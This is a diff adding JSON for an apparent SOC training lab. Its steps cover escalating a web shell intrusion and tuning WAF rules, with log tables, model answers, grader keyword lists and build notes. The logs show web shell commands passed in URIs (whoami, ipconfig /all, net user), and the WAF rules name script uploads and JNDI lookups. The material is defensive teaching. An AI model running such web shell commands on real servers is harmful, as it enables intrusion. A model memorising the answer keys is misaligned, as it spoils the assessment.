+      "h": [
+       "Time",
+       "Source",
+       "Method",
+       "URI",
+       "Status",
+       "Bytes out",
+       "Time taken (ms)"
+      ],
+      "r": [
+       [
+        "01:48:12",
+        "203.0.113.45",
+        "POST",
+        "/api/gallery/upload",
+        "200",
+        "87",
+        "412"
+       ],
+       [
+        "01:48:51",
+        "203.0.113.45",
+        "GET",
+        "/uploads/cover_resize.aspx",
+        "200",
+        "640",
+        "38"
+       ],
+       [
+        "01:49:20",
+        "203.0.113.45",
+        "GET",
+        "/uploads/cover_resize.aspx?c=whoami",
+        "200",
+        "118",
+        "96"
+       ],
+       [
+        "01:50:03",
+        "203.0.113.45",
+        "GET",
+        "/uploads/cover_resize.aspx?c=ipconfig+/all",
+        "200",
+        "1874",
+        "120"
+       ],
+       [
+        "01:53:10",
+        "203.0.113.45",
+        "GET",
+        "/uploads/cover_resize.aspx?c=net+user",
+        "200",
+        "402",
+        "88"
+       ]
+      ]
+     },
+     {
+      "type": "table",
+      "title": "Sysmon, AMN-WEB-01, 01:48-01:54 UTC",
+      "h": [
+       "Time",
+       "Event",
+       "Image (PID, parent PID)",
+       "Detail"
+      ],
+      "r": [
+       [
+        "01:48:12",
+        "11 file create",
+        "w3wp.exe (PID 3844)",
+        "C:\\inetpub\\wwwroot\\uploads\\cover_resize.aspx"
+       ],
+       [
+        "01:49:20",
+        "1 process",
+        "cmd.exe (PID 5120, parent 3844 w3wp.exe)",
+        "cmd.exe /c whoami"
+       ],
+       [
+        "01:49:20",
+        "1 process",
+        "whoami.exe (PID 5136, parent 5120 cmd.exe)",
+        "whoami"
+       ],
+       [
+        "01:50:03",
+        "1 process",
+        "cmd.exe (PID 6208, parent 3844 w3wp.exe)",
+        "cmd.exe /c ipconfig /all"
+       ],
+       [
+        "01:53:10",
+        "1 process",
+        "cmd.exe (PID 7012, parent 3844 w3wp.exe)",
+        "cmd.exe /c net user"
+       ]
+      ]
+     },
+     {
+      "type": "table",
+      "title": "Netflow from AMN-WEB-01, 01:00-02:00 UTC",
+      "h": [
+       "Time",
+       "Source",
+       "Destination",
+       "Port",
+       "Bytes out",
+       "Bytes in",
+       "History"
+      ],
+      "r": [
+       [
+        "01:20:14",
+        "10.50.1.21 (AMN-WEB-01)",
+        "10.50.2.5 (SQL-01)",
+        "1433",
+        "41,220",
+        "310,884",
+        "Daily, for months"
+       ],
+       [
+        "01:54:41",
+        "10.50.1.21 (AMN-WEB-01)",
+        "198.51.100.77",
+        "443",
+        "18,204",
+        "1,022,330",
+        "First connection to this address in 90 days"
+       ]
+      ]
+     }
+    ],
+    "must": [
+     [
+      "AMN-WEB-01"
+     ],
+     [
+      "cover_resize.aspx"
+     ],
+     [
+      "w3wp"
+     ],
+     [
+      "198.51.100.77"
+     ],
+     [
+      "true positive",
+      "true-positive",
+      "TP"
+     ],
+     [
+      "do not delete",
+      "not delete",
+      "not be deleted",
+      "don't delete",
+      "preserve",
+      "hash",
+      "sha256",
+      "kept",
+      "copy",
+      "copied"
+     ],
+     [
+      "MONITOR",
+      "detect"
+     ],
+     [
+      "upload"
+     ]
+    ],
+    "model": "Escalation to IR: true positive, high confidence, web shell through an unrestricted upload on AMN-WEB-01. Timeline (UTC): 01:48:12 POST /api/gallery/upload from 203.0.113.45 returned 200 and cover_resize.aspx appeared in the uploads folder; the WAF rule UPLOAD-SCRIPT-01 was in MONITOR mode, so it was not blocked. 01:48:51 the file was requested. 01:49:20, 01:50:03 and 01:53:10 w3wp.exe (PID 3844) spawned cmd.exe running whoami, ipconfig /all and net user. 01:54:41 AMN-WEB-01 connected to 198.51.100.77:443, a first for this host. Evidence: I have hashed the file and preserved a copy and the logs; do not delete it. Ask: contain AMN-WEB-01, close the upload path, and move UPLOAD-SCRIPT-01 to BLOCK.",
+    "o": "Done when: Incident Response could act on your packet without opening a single log: verdict, timeline in UTC, evidence state and what you ask of them.",
+    "help": {
+     "why": "An escalation is read at once by someone busy. Anything they must re-derive from the logs is time the attacker keeps.",
+     "h1": "Write for a reader who has not seen the alert. What must they know in the first sentence?",
+     "h3": "Build it in four parts. One sentence with your verdict and how sure you are. A timeline, one event per line with its UTC time, taken from the three tables in order: how the file arrived, what the WAF did about it and why, what ran, where the server connected. The state of the evidence and what must not be done to it. Then your ask: what to contain and what to change so it cannot recur. Name the host, the file, the process and the address exactly as the logs do."
+    },
+    "src": [
+     {
+      "k": "read",
+      "sec": "Worked example",
+      "find": "the VERDICT lines at the end: what the packet carries"
+     },
+     {
+      "k": "data",
+      "block": 1,
+      "find": "times and URIs in order"
+     },
+     {
+      "k": "data",
+      "block": 2,
+      "find": "the process rows"
+     }
+    ],
+    "how": {
+     "work": "At work, an L1 analyst does this when handing an intrusion to Incident Response: one message that lets the responder act without opening a log.",
+     "job": "Write the packet for the incident responders: verdict, UTC timeline, evidence state and what you ask of them.",
+     "cards": [
+      {
+       "k": "do",
+       "x": "You will write the packet that goes to the incident responders.\nIt carries your verdict, a timeline in UTC, the state of the evidence and what you ask them to do.\nAt the end they can act on it without opening a log."
+      },
+      {
+       "k": "where",
+       "x": "Read the access log's times and URIs in order.\nWrite each time and each address as the table prints it, and keep UTC.",
+       "on": "data:1"
+      },
+      {
+       "k": "where",
+       "x": "Read the process rows for what was created, by which process and at what time.\nName each thing exactly as the logs do.",
+       "on": "data:2"
+      },
+      {
+       "k": "where",
+       "x": "The worked example ends with a finished verdict.\nRead how it is laid out, not what it says.",
+       "on": "reading:Worked example"
+      },
+      {
+       "k": "example",
+       "x": "A packet has four labelled parts, in this order: verdict, timeline in UTC, state of the evidence, and ask.\nEach part is one to three short lines, and each line can be checked against a log.\nThe facts for each part are in your three tables; nothing on this card is one of them."
+      },
+      {
+       "k": "you",
+       "x": "Open with your verdict by its name, then write the timeline in UTC, one line per step, with each name taken from the logs as printed.\nSay what has and has not been done to the evidence.\nEnd on one clear ask of the responders."
+      },
+      {
+       "k": "check",
+       "x": "The packet is read for the facts a responder would need and for names written as the logs print them. A packet that leaves out a part loses that share. Under 60 words scores nothing."
+      }
+     ],
+     "try": {
+      "kind": "pick",
+      "q": "A different incident, from this log. Which timeline line could a responder check against it without asking you anything?",
+      "data": {
+       "type": "text",
+       "title": "Practice log, mail gateway (UTC)",
+       "md": "```\n03:12:10 rule fwd-ext created, MBX-77\n03:12:44 40 msgs sent to ext-box\n03:13:02 owner m.cruz signs in\n```"
+      },
+      "opt": [
+       "03:12:44 UTC: 40 messages left MBX-77 for ext-box, after rule fwd-ext was created at 03:12:10",
+       "03:12 UTC: rule fwd-ext sent 400 messages out of MBX-77 to ext-box, and the owner m.cruz signed in",
+       "03:20 UTC: 40 messages left MBX-77 for ext-box, which looks like a theft of the owner's mail"
+      ],
+      "key": 0,
+      "yes": "It uses the times, the count and the names the log prints, and adds nothing the log does not show. One line gives a count the log does not hold, and the other gives a time the log lacks and a conclusion.",
+      "no": "Hold each line against the three log lines: the time, the count and each name as printed. A line a responder can trust says only what the log says."
+     }
+    }
+   },
+   {
+    "n": 10,
+    "kind": "write",
+    "pts": 15,
+    "min_words": 50,
+    "t": "Write the WAF mode finding for the web team, who fear blocking real readers and editors. Go rule by rule, using the rule names from the table: say which can move to BLOCK now and what that would cost real users, and which need an exclusion or an allowlist first, and what to exclude or allow.",
+    "data": [
+     {
+      "type": "table",
+      "title": "WAF rules involved last night",
+      "h": [
+       "Rule",
+       "Mode",
+       "Legitimate requests matched in 30 days",
+       "Note"
+      ],
+      "r": [
+       [
+        "UPLOAD-SCRIPT-01",
+        "MONITOR",
+        "0",
+        "No real upload has a server-side script extension"
+       ],
+       [
+        "JNDI-LOOKUP-01",
+        "MONITOR",
+        "0",
+        "Matches only the JNDI lookup string"
+       ],
+       [
+        "SQLI-GENERIC-02",
+        "MONITOR",
+        "37, all on /cms/articles/save",
+        "Editors write about SQL in articles"
+       ],
+       [
+        "SCANNER-UA-01",
+        "MONITOR",
+        "41, all from 10.50.9.15",
+        "Weekly approved scan"
+       ],
+       [
+        "STRUTS-OGNL-01",
+        "MONITOR",
+        "0",
+        "No Struts anywhere in the estate"
+       ],
+       [
+        "ADMIN-PROBE-01",
+        "MONITOR",
+        "0",
+        "Paths do not exist on either server"
+       ]
+      ]
+     }
+    ],
+    "must": [
+     [
+      "UPLOAD-SCRIPT-01"
+     ],
+     [
+      "JNDI-LOOKUP-01"
+     ],
+     [
+      "BLOCK"
+     ],
+     [
+      "legitimate",
+      "readers",
+      "customers",
+      "editors",
+      "users",
+      "genuine",
+      "real"
+     ],
+     [
+      "allowlist",
+      "allow-list",
+      "allow list",
+      "whitelist",
+      "exclusion",
+      "exclude",
+      "exclud",
+      "except",
+      "exempt",
+      "carve",
+      "allow",
+      "bypass"
+     ],
+     [
+      "SQLI-GENERIC-02"
+     ]
+    ],
+    "model": "Finding: all six rules are in MONITOR, so none of last night's attacks was stopped. Move UPLOAD-SCRIPT-01 and JNDI-LOOKUP-01 to BLOCK now: in 30 days neither matched a single legitimate request, so blocking costs no readers or editors anything, and UPLOAD-SCRIPT-01 would have stopped the web shell. Move SCANNER-UA-01 to BLOCK with an allowlist for the approved scanner 10.50.9.15. Move SQLI-GENERIC-02 to BLOCK only after excluding /cms/articles/save, where editors write about SQL; that keeps the newsroom working and still blocks the public pages. STRUTS-OGNL-01 and ADMIN-PROBE-01 also matched nothing legitimate and can move to BLOCK at the same time. Review the blocked-request log for a week after each change.",
+    "o": "Done when: the web team has a rule-by-rule recommendation, each backed by a number from the table, that answers their fear directly.",
+    "help": {
+     "why": "A finding that ignores the other team's worry gets ignored. Showing the cost of each change in their own terms is what gets a rule moved.",
+     "h1": "The web team's fear is a number in the table. Find it for each rule.",
+     "h3": "Go rule by rule. For each, read how many real requests it matched in 30 days and what the note says about them. Where the count is zero, changing the mode costs nobody anything: say so, and name the rules that would have stopped last night's two real events. Where the count is not zero, say who or what matched and how to carve that out before the mode changes. End with how the change will be watched. Use the rule names exactly."
+    },
+    "src": [
+     {
+      "k": "data",
+      "block": 0,
+      "find": "the third column, how often each rule matched real traffic, and the Note beside it"
+     },
+     {
+      "k": "read",
+      "sec": "Recap",
+      "find": "the last line"
+     },
+     {
+      "k": "read",
+      "sec": "Worked example",
+      "find": "the tuning note at the end"
+     }
+    ],
+    "how": {
+     "work": "At work, an L1 analyst does this after an incident that a rule saw and did not stop: they write the tuning finding for the team that owns the WAF, in terms that team can accept.",
+     "job": "Write the rule-by-rule recommendation for the web team: what can move now, what needs a change first, and why.",
+     "cards": [
+      {
+       "k": "do",
+       "x": "You will write a recommendation for the web team, one rule at a time.\nThey worry about turning people away, so each rule needs a figure from the table and a plain answer to that worry.\nAt the end they know what is safe to switch now."
+      },
+      {
+       "k": "where",
+       "x": "This table is the only evidence.\nRead all four columns for each rule, and the `Note` beside the count of matches.",
+       "on": "data:0"
+      },
+      {
+       "k": "example",
+       "x": "Invented rule `LFI-PASSWD-05`, with a row of its own.\nWrite one sentence in four slots: its name, its figure from the table, what that figure means for people, and the move.\nTake every slot from that rule's own row, and never carry one rule's sentence over to the next."
+      },
+      {
+       "k": "you",
+       "x": "Go through the table row by row and use each rule's name as printed.\nFor each, give the figure from its row and what it means for the people the web team worries about.\nSay what each move costs them and what must be done first, if anything."
+      },
+      {
+       "k": "check",
+       "x": "The recommendation is read rule by rule, against the table and the web team's worry. A rule left out loses that share. Under 50 words scores nothing."
+      }
+     ],
+     "try": {
+      "kind": "pick",
+      "q": "A different team, a different tool. The mail team fears losing messages that matter, and its gateway rules are all in log-only mode. Which sentence about one rule lets the team decide?",
+      "opt": [
+       "Rule URL-SHORT-01 is the noisiest rule on the gateway, so switching it to rejecting will cut the most spam and should be done at the next change window.",
+       "Rule ATT-EXE-03 matched 0 staff messages in 30 days, so rejecting what it catches costs nobody a message; I recommend switching it from log-only now.",
+       "Rule PDF-MACRO-02 matched 212 messages in 30 days, which is a lot, so I recommend switching it to rejecting straight away to be safe."
+      ],
+      "key": 1,
+      "yes": "It gives a figure from 30 days of staff mail and says what the change costs the people the team worries about. One sentence has no figure, and the other has a figure with no word on whose mail it was.",
+      "no": "Look for a sentence that gives a figure from the evidence and says what it means for the people the team worries about, not only how risky the rule sounds."
+     }
+    }
+   }
+  ]
+ },
+ "written": [
+  "The 30-alert queue for Lab 1.9: the chapter names the dataset (media-waf-30) but supplies none, and the platform has no query tool, so the 30 alerts are given as 3 weather groups (18, 5 and 2 alerts) and 5 single alerts. The groups follow the cold open (scanner strings, a framework the site does not run, admin probes that returned 404); counts are adjusted so that 30 includes the three real events and two decoys.",
+  "Hosts and logs: AMN-WEB-01 (IIS, ASP.NET portal and upload API) and AMN-WEB-02 (nginx and Tomcat), WAF rule names, IIS and nginx lines, Sysmon rows and netflow, written for the platform. The web shell event follows the chapter's worked example shape (upload 200 in MONITOR, file requested 39 seconds later, w3wp.exe spawning cmd.exe three times, first-ever egress) but with a different file name and addresses. All external addresses use documentation ranges.",
+  "The three real events: the web shell (success), a failed SQL injection against an applicable article page (400, no follow-on), and a Log4j-style JNDI header on the search service (200, callback to a first-ever destination, vulnerable version in the SBOM). The chapter says the third is subtle without saying how. Two decoys were added so the lab has non-true-positive verdicts: an approved internal scanner (benign true positive) and an editor's article containing SQL text (false positive).",
+  "Task 1 (triage all 30 in 90 minutes) became a pick of what to aggregate; the timer cannot run on the platform. Task 4 (WAF memo) is a write step; the rule table with its 30-day legitimate-match counts is invented for the lab. Points: weather 20 (12, 4, 4), three real events 40 (16, 10, 14), reconstruction and evidence 25 (8, 7, 10), WAF memo 15. The web shell verdict is critical; the lab has no way to delete a file, so the delete fail is covered by the pick on step 8.",
+  "Desk build (15 Dec 2026): a 'Show me how' guide on all 10 steps. Step 1: the admin-probe group G3 (2 alerts) became the single alert WAF-2203 (2 requests) and G1 went from 18 to 19 alerts, so the weather is no longer exactly the three 'G' rows and the total stays 30 (25 weather, 5 survivors); option, table row and 'why' rewritten to match. Step 6: a vulnerability-register sentence (CVE-2021-44228, Log4j 2 before 2.15.0) added to the software note so the version means something to a new analyst, and the two netflow rows put in time order. Step 7: second label reworded to 'Parent process of the three cmd.exe shells', more accepted forms, instruction says the form of the answers. Step 8: four wrong options rewritten as mistakes a junior makes (delete, watch, reboot, request the file), 'why' covers each. Steps 9 and 10: instructions now ask for everything the check looks for, word groups widened with the synonyms a good answer uses, and the step 10 model answer names the two remaining rules.",
+  "22 Dec 2026, batch 5: the guide of every step was written as points with chips, a one-line job and a practice item (how.try) on other material (a four-item alert table for another night, six invented web alerts and a log of another server, three note sentences about other servers and rules). No question, option, key or points changed. Written by the platform; not reviewed by a practising SOC analyst.",
+  "22 Dec 2026, batch 5 round 1 (verifier fixes): steps 1, 2, 8, 9 and 10 practice items and the step 1, 2 and 10 examples reworked. Step 1's practice now sorts a refused request and a mismatched Windows path against one real target; step 2's practice is an indeterminate verdict about an unexplained cookie; step 8's right option moved; step 9's practice asks for a clear ask on another host; step 10's practice is a rule that needs a path set aside first.",
+  "Guide fixes, batch 5 round 2 (22 Dec 2026): step 1's practice rebuilt on three other items (a real file-name target kept for a look, path strings at pages with no input, a scanner aimed at a site the server does not host), so nothing refused counts as weather. Practices of steps 3 to 6 now carry verdicts and reasons that no step of the task has (data returned in the answer, a stale reputation list, a vendor's known fault, a lost log); step 2 keeps its unknown-cookie case. Step 4's cards say 'read every row' and its example is a timeline of a scheduled task. Step 5's example is an attempt, answer and effect on another attack class. Step 7's practice asks other boxes on another log and the example reads a parent process. Step 8's example and decoy no longer match the step's options. Step 9's example shows the four labels only. Step 10's practice asks which rule can move to blocking now. No question, option, key or points changed.",
+  "23 Dec 2026, V1-C09 correction and guide pass: (1) reading, worked example: a 404 now shows 146 bytes (was 4) and the three shells are credited to Sysmon (EID 1), not to IIS logs, as the lab already does; no step, option or key changed. (2) Guide only: step 1 practice rebuilt on other causes (a source refused at the edge, a redirect, a usual-size answer on a page that takes input); step 6 example and cards no longer list the deciding checks; step 8 practice now teaches what a move changes and who decides, and no card points at one failure mode; step 10 practice is a pick of three sample sentences from another subject. The practice right options are now within 1.3 times the length of the others; steps 2, 3 and 5 use the same neutral reading loop so wording does not sort the verdicts; the keyword lists were removed from the guide of the two write steps; step 4 no longer asks for the seconds between rows, which is step 7's box. Written for the platform and not reviewed by a practising analyst.",
+  "Repair round (23 Dec 2026): hints and Read first lines for steps 1, 2, 3, 6 and 8 made generic; step 1 option for WAF-2219 no longer calls it a scanner; step 8 practice options evened in length, one wrong option now informs the team and acts first, and the 'who decides' wording is gone from the practice and cards. No key, order or points changed. Written by the platform; not reviewed by a practising SOC analyst.",
+  "23 Dec 2026, typed search (docs/TASKS.md section 8), written by the platform and not reviewed by a practising SOC analyst. Step 1 changed from ticking grouped items to a search the learner types and runs: same step number, same 12 points, same answer (the 19 no-parameter alerts, the 5 Struts alerts and WAF-2203 are the weather; 25 of 30, as the Inbox reply says). It is now all or nothing, where each right tick earned a share. The grouped table of 8 items became a table of the 30 alerts, one row each (WAF-2201 to WAF-2230): the six named alerts keep their rule, target, source, response and size, and the other 24 are the old G1 and G2 rows written out, with invented alert numbers, nine external sources for the 19 and three for the 5, and page sizes of about 41 KB. The WAF mode moved from a column to the table's title. The note that the four pages take no parameters and what a normal visit and the not-found page return moved from the table into the instruction. Task text changed to match: card.do and card.read. Guide and practice item rewritten for a typed search, on a mail gateway table."
+ ]
+}
